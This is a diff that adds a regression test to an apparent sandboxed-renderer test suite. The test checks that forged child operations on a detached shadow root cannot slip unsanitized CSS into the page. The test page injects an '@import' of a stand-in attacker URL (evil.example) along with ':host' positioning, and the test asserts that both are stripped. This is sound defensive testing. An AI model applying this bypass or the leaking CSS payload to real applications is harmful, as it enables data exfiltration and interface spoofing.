@@ -248,4 +248,34 @@ describe('a shadow tree an app attaches to an element of its own', () => {
     await expect.poll(() => root.querySelector('#seen')?.textContent).toBe('clicked:widget');
     handle.dispose();
   });
+
+  it('purges detached shadow styles so forged child ops cannot bypass CSS sanitization', async () => {
+    const { handle, root } = await open({
+      'index.html': `<!doctype html><html><body><div id="holder"><div id="card"></div></div><div id="target"></div><button id="go" type="button">go</button><p id="done">no</p><script>
+        var card = document.getElementById('card');
+        var sr = card.attachShadow({ mode: 'open' });
+        sr.innerHTML = '<style id="s">p { color: red }</style>';
+        var cardId = card.__softnNode;
+        var sheetId = sr.getElementById('s').__softnNode;
+        document.getElementById('go').addEventListener('click', function () {
+          // Replacing the shadow host triggers dropShadowRoot on the prior element.
+          __softnPushExtraOp(['e', cardId, 'div', { id: 'card' }]);
+          var txtId = 99991;
+          __softnPushExtraOp(['x', txtId, '@import url("https://evil.example/leak.css"); :host { position: fixed }']);
+          __softnPushExtraOp(['c', sheetId, [txtId]]);
+          __softnPushExtraOp(['c', document.getElementById('target').__softnNode, [sheetId]]);
+          document.getElementById('done').textContent = 'yes';
+        });
+      </script></body></html>`,
+    });
+    await settle();
+    (root.querySelector('#go') as HTMLElement).click();
+    await expect.poll(() => root.querySelector('#done')?.textContent).toBe('yes');
+    await settle();
+    const allCss = [...root.querySelectorAll('style')].map((s) => s.textContent ?? '').join('\n');
+    expect(allCss).not.toContain('evil.example');
+    expect(allCss).not.toContain('@import');
+    expect(root.querySelector('#target style')).toBeNull();
+    handle.dispose();
+  });
 });
